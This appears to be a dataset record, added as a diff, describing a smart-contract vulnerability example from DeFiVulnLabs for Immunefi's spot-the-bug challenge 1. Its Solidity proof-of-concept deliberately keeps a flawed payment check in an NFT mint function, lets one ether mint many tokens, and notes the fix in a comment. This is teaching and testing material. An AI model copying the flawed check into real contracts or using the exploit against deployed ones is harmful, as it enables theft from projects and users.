@@ -1,0 +1,21 @@
+{
+  "id": "defivuln_immunefi_spotthebugch",
+  "slug": "immunefispotthe_immunefispotthe",
+  "vuln_type": "Immunefi #Spotthebugchallenge 1",
+  "protocol_name": "Immunefi spotthebugchallenge 1",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Smart contract vulnerability example: Immunefi #spotthebugchallenge 1",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.18;\n\nimport \"forge-std/Test.sol\";\nimport \"@openzeppelin/contracts/token/ERC721/ERC721.sol\";\nimport \"@openzeppelin/contracts/access/Ownable.sol\";\nimport \"@openzeppelin/contracts/utils/Counters.sol\";\n\n// Immunefi #spotthebugchallenge!\n// https://twitter.com/immunefi/status/1557301712549023745\n\ncontract ContractTest is Test {\n    HerToken HerTokenContract;\n\n    function testSafeMint() public {\n        HerTokenContract = new HerToken();\n\n        HerTokenContract.safeMint{value: 1 ether}(address(this), 10);\n        console.log(\n            \"Due to incorrect check msg.value, we can mint many NFTs with 1 Eth.\"\n        );\n        console.log(\"NFT minted:\", HerTokenContract.balanceOf(address(this)));\n    }\n\n    function onERC721Received(\n        address,\n        address,\n        uint256,\n        bytes memory\n    ) public returns (bytes4) {\n        //   HerTokenContract.safeMint{value: 1 ether}(address(this),30);\n        return this.onERC721Received.selector;\n    }\n\n    receive() external payable {}\n}\n\ncontract HerToken is ERC721, Ownable, Test {\n    uint128 constant MINT_PRICE = 1 ether;\n    uint128 constant MAX_SUPPLY = 10000;\n    uint mintIndex;\n    using Counters for Counters.Counter;\n    Counters.Counter private _tokenIdCounter;\n\n    constructor() payable ERC721(\"HarToken\", \"HRT\") {}\n\n    function safeMint(address to, uint256 amount) public payable {\n        require(\n            _tokenIdCounter.current() + amount < MAX_SUPPLY,\n            \"Cannot mint given amount.\"\n        );\n        require(amount > 0, \"Must give a mint amount.\");\n        //fix require(msg.value >= MINT_PRICE * amount, \"Insufficient Ether.\");\n        // before the loop\n        for (uint256 i = 0; i < amount; i++) {\n            require(msg.value >= MINT_PRICE, \"Insufficient Ether.\");\n\n            mintIndex = _tokenIdCounter.current();\n            console.log(\"mintIndex\", mintIndex);\n            _safeMint(to, mintIndex); // no reentrancy issue, because we can not control tokenid.\n            _tokenIdCounter.increment();\n        }\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/Immunefi_ch1.sol"
+  }
+}
